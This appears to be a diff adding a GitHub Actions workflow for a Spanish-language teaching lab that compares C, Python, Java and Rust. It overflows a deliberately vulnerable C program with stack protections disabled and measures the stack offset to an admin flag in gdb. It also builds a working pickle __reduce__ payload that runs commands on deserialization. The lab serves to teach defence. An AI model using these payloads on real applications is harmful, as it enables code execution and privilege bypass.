@@ -1,0 +1,110 @@
+name: Lab comparativa de lenguajes (C, Python, Java, Rust)
+on: workflow_dispatch
+permissions:
+  contents: read
+jobs:
+  c:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7
+      - name: Fase 0 - construir imagen del laboratorio C
+        working-directory: practicas/lenguajes
+        run: docker build -q -f Dockerfile.c -t pps-lab-c:1.0 .
+      - name: Fase 1 - C
+        working-directory: practicas/lenguajes
+        run: |
+          docker run --rm --cap-add=SYS_PTRACE --security-opt seccomp=unconfined pps-lab-c:1.0 bash -c '
+          set -x
+          gcc --version | head -1
+          echo "### 1a. Sin protecciones (-fno-stack-protector -z execstack -no-pie)"
+          gcc -fno-stack-protector -z execstack -no-pie vuln_c.c -o vuln_c_inseguro 2>&1
+          ./vuln_c_inseguro hola
+          ./vuln_c_inseguro AAAAAAAAAAAAAAAAAAAAAAAA; echo "exit=$?"
+          echo "### 1a-bis. Misma entrada, 16 chars exactos (limite)"
+          ./vuln_c_inseguro AAAAAAAAAAAAAAA; echo "exit=$?"
+          echo "### Disposicion en pila (gdb, direcciones de buffer y es_admin)"
+          gcc -g -O0 -fno-stack-protector -z execstack -no-pie vuln_c.c -o vuln_c_dbg
+          gdb -q -batch -ex "break procesar_usuario" -ex "run AAAAAAAAAAAAAAAAAAAAAAAA" -ex "next" -ex "next" -ex "print &buffer" -ex "print &es_admin" -ex "print (long)&es_admin-(long)&buffer" -ex "finish" ./vuln_c_dbg 2>&1 | tail -25
+          echo "### 1b. Con protecciones por defecto de este gcc (sin flags)"
+          gcc vuln_c.c -o vuln_c_defecto; ./vuln_c_defecto AAAAAAAAAAAAAAAAAAAAAAAA; echo "exit=$?"
+          echo "### 1c. Con -fstack-protector-strong (valor por defecto de Debian/Ubuntu)"
+          gcc -fstack-protector-strong vuln_c.c -o vuln_c_protegido; ./vuln_c_protegido AAAAAAAAAAAAAAAAAAAAAAAA; echo "exit=$?"
+          echo "### 1d. Endurecido: -O2 -D_FORTIFY_SOURCE=3 -fstack-protector-strong -fPIE -pie -Wl,-z,relro,-z,now"
+          gcc -O2 -D_FORTIFY_SOURCE=3 -fstack-protector-strong -fPIE -pie -Wl,-z,relro,-z,now vuln_c.c -o vuln_c_hard 2>&1; ./vuln_c_hard AAAAAAAAAAAAAAAAAAAAAAAA; echo "exit=$?"
+          echo "### Aviso de compilacion con -Wall -Wextra -Wformat-security"
+          gcc -Wall -Wextra -O2 -c vuln_c.c -o /dev/null 2>&1 | head
+          '
+  python:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7
+      - name: Fase 0 - construir imagen del laboratorio Python
+        working-directory: practicas/lenguajes
+        run: docker build -q -f Dockerfile.python -t pps-lab-python:1.0 .
+      - name: Fase 1 - Python
+        working-directory: practicas/lenguajes
+        run: |
+          docker run --rm pps-lab-python:1.0 bash -c '
+          set -x
+          python3 --version
+          python3 app_py.py AAAAAAAAAAAAAAAAAAAAAAAA
+          python3 app_py.py
+          echo "### Token legitimo (admin=True): pickle de un dict"
+          TOK=$(python3 -c "import pickle,base64;print(base64.b64encode(pickle.dumps({\"admin\":True})).decode())")
+          echo "token=$TOK"
+          python3 app_py.py usuario "$TOK"
+          echo "### Token malicioso: objeto pickle con __reduce__ que ejecuta un comando INOCUO (echo/id) en este contenedor desechable"
+          EVIL=$(python3 -c "
+          import pickle,base64,os
+          class E:
+              def __reduce__(self):
+                  return (os.system, (\"echo [RCE-DEMO] comando ejecutado por pickle.loads; id\",))
+          print(base64.b64encode(pickle.dumps(E())).decode())")
+          echo "token=$EVIL"
+          python3 app_py.py usuario "$EVIL"; echo "exit=$?"
+          '
+  java:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7
+      - name: Fase 0 - construir imagen del laboratorio Java
+        working-directory: practicas/lenguajes
+        run: docker build -q -f Dockerfile.java -t pps-lab-java:1.0 .
+      - name: Fase 1 - Java
+        working-directory: practicas/lenguajes
+        run: |
+          docker run --rm pps-lab-java:1.0 bash -c '
+          set -x
+          javac -version
+          javac AppJava.java
+          java AppJava hola
+          java AppJava AAAAAAAAAAAAAAAAAAAAAAAA; echo "exit=$?"
+          echo "### 16 caracteres exactos (limite) y 17"
+          java AppJava AAAAAAAAAAAAAAAA; echo "exit=$?"
+          java AppJava AAAAAAAAAAAAAAAAA; echo "exit=$?"
+          echo "### 500 caracteres"
+          java AppJava $(python3 -c "print(\"A\"*500)" 2>/dev/null || printf "A%.0s" $(seq 1 500)) 2>&1 | head -3
+          echo "### javap: bytecode con comprobacion de limites (castore)"
+          javap -c -p AppJava | grep -n -E "castore|newarray|iconst_0" | head
+          '
+  rust:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7
+      - name: Fase 0 - construir imagen del laboratorio Rust
+        working-directory: practicas/lenguajes
+        run: docker build -q -f Dockerfile.rust -t pps-lab-rust:1.0 .
+      - name: Fase 1 - Rust
+        working-directory: practicas/lenguajes
+        run: |
+          docker run --rm -v "$PWD":/src:ro pps-lab-rust:1.0 bash -c '
+          set -x
+          rustc --version
+          rustc main.rs -o main 2>&1
+          ./main hola
+          ./main AAAAAAAAAAAAAAAAAAAAAAAA; echo "exit=$?"
+          echo "### Variante SIN control (buffer[i] = bytes[i] en bucle)"
+          cp /src/main_panic.rs . && rustc main_panic.rs -o main_panic 2>&1
+          ./main_panic hola
+          RUST_BACKTRACE=0 ./main_panic AAAAAAAAAAAAAAAAAAAAAAAA; echo "exit=$?"
+          '
